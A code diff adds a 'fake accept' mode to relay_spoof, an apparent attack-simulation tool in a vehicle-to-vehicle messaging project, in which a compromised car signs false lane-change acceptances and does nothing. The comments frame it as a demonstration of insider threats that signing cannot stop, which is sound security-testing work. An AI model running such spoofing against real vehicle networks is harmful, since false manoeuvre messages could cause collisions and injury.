@@ -20,6 +20,10 @@
  *                                "stopped object 15 m ahead of me" warnings through its own
  *                                relayd, on an empty road. Signing cannot stop this; the
  *                                cars behind must catch it with their own sensors.
+ *   relay_spoof -a DELAY_S       FAKE ACCEPT: a hacked car with the key answers every lane-
+ *                                change REQUEST it hears with a signed ACCEPT ("I am making
+ *                                room") and does nothing. A requester that trusted ACCEPT
+ *                                would steer into the car beside it.
  *
  * Without the fleet key it cannot sign a new message, so forgeries are dropped by cars
  * running relayd -k. A replayed message carries a valid signature, but the signed send
@@ -37,6 +41,28 @@
 #include "carlink.h"
 #include "relay.h"
 #include "relay_api.h"
+
+#include <errno.h>
+/* a hacked car with the key: fake ACCEPTs to every lane-change request */
+static int fake_accept(double delay) {
+    relay_t *r = relay_open();
+    if (!r || relay_subscribe(r, RELAY_T_MANOEUVRE, RELAY_T_MANOEUVRE) != 0) { perror("relay_spoof: /dev/relay"); return 1; }
+    uint64_t start = car_now_ns() + (uint64_t)(delay * 1e9);
+    unsigned sent = 0;
+    struct relay_msg m;
+    for (int i = 0; i < 600; i++) {                      /* at most 60 s */
+        if (relay_recv(r, &m, 100) < (ssize_t)sizeof(struct relay_manoeuvre)) continue;
+        struct relay_manoeuvre q;
+        memcpy(&q, m.payload, sizeof q);
+        if (q.op != MNV_REQUEST || car_now_ns() < start) continue;
+        struct relay_manoeuvre a = { .op = MNV_ACCEPT, .what = MNV_ACT_SLOW_DOWN, .from_lane = q.from_lane,
+                                     .to_lane = q.to_lane, .nonce = q.nonce, .speed_cms = q.speed_cms };
+        if (relay_send_manoeuvre(r, &a) == 0 && ++sent == 1)
+            printf("relay_spoof: FAKE ACCEPT: answering lane-change requests with 'making room' and doing nothing\n");
+    }
+    printf("relay_spoof: sent %u fake accepts\n", sent);
+    return 0;
+}
 
 /* a hacked car with the key: lie through this car's own relayd */
 static int lie(double delay) {
@@ -59,11 +85,12 @@ int main(int argc, char **argv) {
     const char *record = NULL, *replay = NULL;
     double tamper = -1;
     int opt;
-    while ((opt = getopt(argc, argv, "w:p:t:l:")) != -1) {
+    while ((opt = getopt(argc, argv, "w:p:t:l:a:")) != -1) {
         if (opt == 'w') record = optarg;
         else if (opt == 'p') replay = optarg;
         else if (opt == 't') tamper = atof(optarg);
         else if (opt == 'l') { setvbuf(stdout, NULL, _IOLBF, 0); return lie(atof(optarg)); }
+        else if (opt == 'a') { setvbuf(stdout, NULL, _IOLBF, 0); return fake_accept(atof(optarg)); }
         else { fprintf(stderr, "usage: relay_spoof [-w FILE | -p FILE | -t DELAY_S | -l DELAY_S] [DELAY_S]\n"); return 1; }
     }
     double delay = optind < argc ? atof(argv[optind]) : 3.0;
